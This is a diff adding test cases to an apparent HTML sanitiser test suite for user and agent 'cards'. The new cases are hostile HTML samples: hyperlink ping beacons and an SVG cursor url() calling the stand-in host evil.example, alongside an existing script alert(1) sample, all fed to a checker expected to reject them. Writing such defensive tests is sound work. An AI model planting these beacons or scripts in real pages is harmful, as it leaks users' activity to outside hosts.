@@ -382,6 +382,18 @@ describe("card-checker hardening for user cards and computed/agent cards", () =>
         '<video> tag',
         '<!doctype html><html><body><video src="data:video/mp4;base64,AAAA"></video><h1>Hi</h1></body></html>',
       ],
+      [
+        'hyperlink ping attribute',
+        '<!doctype html><html><body><a href="#top" ping="https://evil.example/beacon">Click</a><h1>Hi</h1></body></html>',
+      ],
+      [
+        'SVG cursor url() attribute',
+        '<!doctype html><html><body><svg viewBox="0 0 10 10"><rect cursor="url(https://evil.example/a.cur)" width="10" height="10"/></svg><h1>Hi</h1></body></html>',
+      ],
+      [
+        'SVG cursor fragment attribute',
+        '<!doctype html><html><body><svg viewBox="0 0 10 10"><rect cursor="url(#x)" width="10" height="10"/></svg><h1>Hi</h1></body></html>',
+      ],
     ];
 
     const ctx = makeContext({ userCardIds: new Set(["user-sec-1"]) });
@@ -460,6 +472,9 @@ describe("card-checker hardening for user cards and computed/agent cards", () =>
 
     const badSuggestion = `<!doctype html><html><body><div class="figure"><svg viewBox="0 0 100 50"><script>alert(1)</script></svg></div><h1>Suggest</h1></body></html>`;
     assert.ok((await findCardProblem(makeContext(), inspectCardHtml(badSuggestion), suggestionRecord, "bad-suggestion")) !== undefined);
+
+    const badPingInsight = `<!doctype html><html><body><div class="figure"><img src="${PNG_DATA_URL}"></div><a href="#top" ping="https://evil.example/p">Ref</a><h1>Insight</h1></body></html>`;
+    assert.ok((await findCardProblem(makeContext(), inspectCardHtml(badPingInsight), insightRecord, "bad-ping-insight")) !== undefined);
   });
 
   test("rejects deeply nested HTML (5,000+ divs) cleanly without throwing RangeError", async () => {
